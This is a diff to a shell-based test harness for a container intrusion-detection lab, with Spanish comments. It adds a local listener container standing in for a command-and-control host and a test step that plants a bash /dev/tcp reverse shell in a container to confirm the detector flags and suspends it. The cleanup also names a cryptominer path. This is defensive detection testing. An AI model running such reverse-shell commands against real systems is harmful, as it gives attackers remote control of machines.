@@ -32,7 +32,7 @@ cleanup() {
     for d in /sys/fs/cgroup/system.slice/docker-*.scope /sys/fs/cgroup/machine.slice/libpod-*.scope; do
         [ -w "$d/cgroup.freeze" ] && echo 0 > "$d/cgroup.freeze"
     done
-    docker rm -f arxlab-web arxlab-app >/dev/null 2>&1
+    docker rm -f arxlab-web arxlab-app arxlab-c2 >/dev/null 2>&1
     [ -n "$HAVE_PODMAN" ] && podman rm -f arxlab-papp >/dev/null 2>&1
     pkill -CONT -f '/(tmp/xmrig|opt/tool|opt/adm)' 2>/dev/null
     nft delete table inet arx 2>/dev/null
@@ -70,7 +70,7 @@ for line in open(sys.argv[1], errors="replace"):
         e = json.loads(line)
     except ValueError:
         continue
-    if e.get("sev") in ("high", "crit") and e.get("kind") != "container_drift":
+    if e.get("sev") in ("high", "crit") and e.get("kind") not in ("container_drift", "reverse_shell"):  # lo plantado
         n += 1
         print("    FP:", e.get("kind"), str(e.get("detail"))[:160])
 sys.exit(1 if n else 0)
@@ -82,6 +82,8 @@ mkdir -p "$W/trig" "$W/ptrig"
 docker pull -q "$IMG" >/dev/null && docker pull -q "$WEB" >/dev/null
 docker run -d --name arxlab-web -p 18080:80 "$WEB" >/dev/null
 docker run -d --name arxlab-app -v "$W/trig:/trig" "$IMG" sh -c "$LOOP" >/dev/null
+# el «C2» de la reverse shell: otro contenedor que escucha (busybox nc) y no manda nada
+docker run -d --name arxlab-c2 "$WEB" sh -c 'while true; do sleep 600 | nc -l -p 4444; done' >/dev/null
 if [ -n "$HAVE_PODMAN" ]; then
     podman run -d --name arxlab-papp -v "$W/ptrig:/trig" "$IMG" sh -c "$LOOP" >/dev/null || HAVE_PODMAN=""
 fi
@@ -131,6 +133,16 @@ sweep --enforce
 check "hallazgo alto de drift" incident container_drift high /opt/tool
 check "proceso suspendido" bash -c "[ \"\$(ps -o stat= -p $P | tr -d ' ' | cut -c1)\" = T ]"
 check "contenedor NO congelado" bash -c "! grep -qx 1 /sys/fs/cgroup/$CG/cgroup.freeze"
+
+step "reverse shell dentro de un contenedor con red bridge (bash /dev/tcp): se ve y se corta"
+C2=$(docker inspect -f '{{range .NetworkSettings.Networks}}{{.IPAddress}}{{end}}' arxlab-c2)
+rce "$W/trig" "exec bash -c 'exec bash -i >& /dev/tcp/$C2/4444 0>&1'"
+wait_for 15 bash -c "pgrep -f '^bash -i' >/dev/null" || true
+P=$(pgrep -f '^bash -i' | head -1)
+sweep --enforce
+check "hallazgo de reverse shell en el contenedor ($C2)" incident reverse_shell crit "$C2"
+check "la shell queda suspendida" bash -c "[ \"\$(ps -o stat= -p ${P:-0} | tr -d ' ' | cut -c1)\" = T ]"
+docker restart -t 1 arxlab-app >/dev/null
 
 step "docker exec de un administrador que ejecuta algo soltado: solo se registra"
 docker exec -d arxlab-app sh -c 'cp /bin/sleep /opt/adm && exec /opt/adm 600'
